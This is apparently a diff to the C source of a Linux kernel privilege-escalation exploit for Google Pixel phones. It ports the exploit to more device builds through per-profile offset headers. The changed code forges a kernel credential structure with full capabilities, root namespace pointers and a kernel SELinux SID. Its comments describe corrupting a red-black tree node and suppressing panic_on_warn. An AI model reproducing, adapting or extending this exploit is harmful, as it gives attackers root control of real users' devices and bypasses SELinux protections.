@@ -44,8 +44,14 @@
 /* All kernel-build-specific constants (sites, cache sizes, struct offsets,
  * link-time symbols) live in the profile headers; only exploit tuning stays
  * here. Each device build compiles one payload with its own header. */
-#ifdef PIXEL_PROFILE_PIXEL9
+#if defined(PIXEL_PROFILE_PIXEL9)
 #include "offsets_pixel9.h"
+#elif defined(PIXEL_PROFILE_STALLION)
+#include "offsets_stallion.h"
+#elif defined(PIXEL_PROFILE_PIXEL10)
+#include "offsets_pixel10.h"
+#elif defined(PIXEL_PROFILE_PIXEL11)
+#include "offsets_pixel11.h"
 #else
 #include "offsets.h"
 #endif
@@ -1663,18 +1669,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
              * WARN_ON_ONCE(RB_EMPTY_NODE) in timerqueue_del; calling it is
              * safe because the fake path pre-zeroes panic_on_warn.
              *
-             * After the erase (6.1 cred layout):
-             *   +0x00 usage|uid = parent color A (uid is dirty)
-             *   +0x08 gid|suid  = target, written by __rb_change_child
-             *   +0x10 sgid|euid = rb_left (target)
-             * uid and euid are repaired by later zero plants; suid/sgid
-             * keep the target value, which is harmless for the exec.
+             * The rb_node overlays the first 0x18 bytes of struct cred:
+             * on 6.1 that is usage|uid (dirty), gid|suid (target), and
+             * sgid|euid (target); on 6.12 usage is 8 bytes, so it is usage
+             * (A), uid/gid (rb_right/target) and suid/sgid (rb_left/target)
+             * while euid/egid stay zero. The per-profile field offsets below
+             * build the fake cred, and the repair plants in pixel_main.inc
+             * zero the dirty id fields.
              */
             size_t blob = 0, cand[] = {0x1f00, 0x1000, 0x1800, 0x800,
                                        0x100, 0x0};
             int fit = 0;
 
-            if (off + 0xb0 > 0x2000)
+            if (off + CRED_REQ > 0x2000)
             {
                 logf("[-] plant%d fake cred spills off=%#zx; retryable\n",
                      tag, off);
@@ -1691,7 +1698,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
                 if (b + 0x40 > 0x2000)
                     continue;
-                if (b < off + 0xb0 && off < b + 0x40)
+                if (b < off + CRED_REQ && off < b + 0x40)
                     continue;
                 blob = b;
                 fit = 1;
@@ -1711,20 +1718,21 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
                 build_payload(payload, off, V + 0x78, target);
                 /* The node fields at +0x00 and +0x10 are already set; fill
-                 * in the rest of the fake cred around them. */
-                *(unsigned long long *)(pc + 0x28) = FULLCAP; /* inherit */
-                *(unsigned long long *)(pc + 0x30) = FULLCAP; /* permitted */
-                *(unsigned long long *)(pc + 0x38) = FULLCAP; /* effective */
-                *(unsigned long long *)(pc + 0x40) = FULLCAP; /* bset */
-                *(unsigned long long *)(pc + 0x48) = FULLCAP; /* ambient */
-                *(unsigned long long *)(pc + 0x78) = page + blob;
-                *(unsigned long long *)(pc + 0x80) =
+                 * in the rest of the fake cred around them with the profile's
+                 * struct cred layout. */
+                *(unsigned long long *)(pc + OFF_CRED_CAP_INHERITABLE) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_CAP_PERMITTED) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_CAP_EFFECTIVE) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_CAP_BSET) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_CAP_AMBIENT) = FULLCAP;
+                *(unsigned long long *)(pc + OFF_CRED_SECURITY) = page + blob;
+                *(unsigned long long *)(pc + OFF_CRED_USER) =
                     ROOT_USER_STATIC + g_slide;
-                *(unsigned long long *)(pc + 0x88) =
+                *(unsigned long long *)(pc + OFF_CRED_USER_NS) =
                     INIT_USER_NS_STATIC + g_slide;
-                *(unsigned long long *)(pc + 0x90) =
+                *(unsigned long long *)(pc + OFF_CRED_UCOUNTS) =
                     INIT_UCOUNTS_STATIC + g_slide;
-                *(unsigned long long *)(pc + 0x98) =
+                *(unsigned long long *)(pc + OFF_CRED_GROUP_INFO) =
                     INIT_GROUPS_STATIC + g_slide;
                 *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF) =
                     SELINUX_SID_KERNEL;                    /* osid */
